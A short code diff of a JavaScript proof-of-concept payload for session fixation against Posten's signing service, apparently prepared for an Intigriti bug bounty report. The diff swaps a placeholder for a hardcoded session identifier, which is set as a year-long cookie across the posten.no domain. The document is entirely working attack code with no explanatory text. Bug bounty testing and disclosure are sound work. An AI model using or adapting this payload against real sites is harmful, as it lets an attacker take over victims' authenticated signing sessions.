@@ -1,5 +1,2 @@
-// PoC payload - Posten Signering session fixation delivery (Intigriti POSTENBRINGAS-PO9RQKWI)
-// Writes an attacker-held, pre-login session identifier as a persistent *.posten.no cookie.
-var ID = "PLACEHOLDER";
-document.cookie = "SIGNATURE_SESSION=" + ID +
-  ";domain=posten.no;path=/;max-age=31536000;secure";
+// PoC payload - Posten Signering session fixation delivery
+document.cookie="SIGNATURE_SESSION=e8d62d08-18a0-48ed-abe7-439f3e57145d;domain=posten.no;path=/;max-age=31536000;secure";
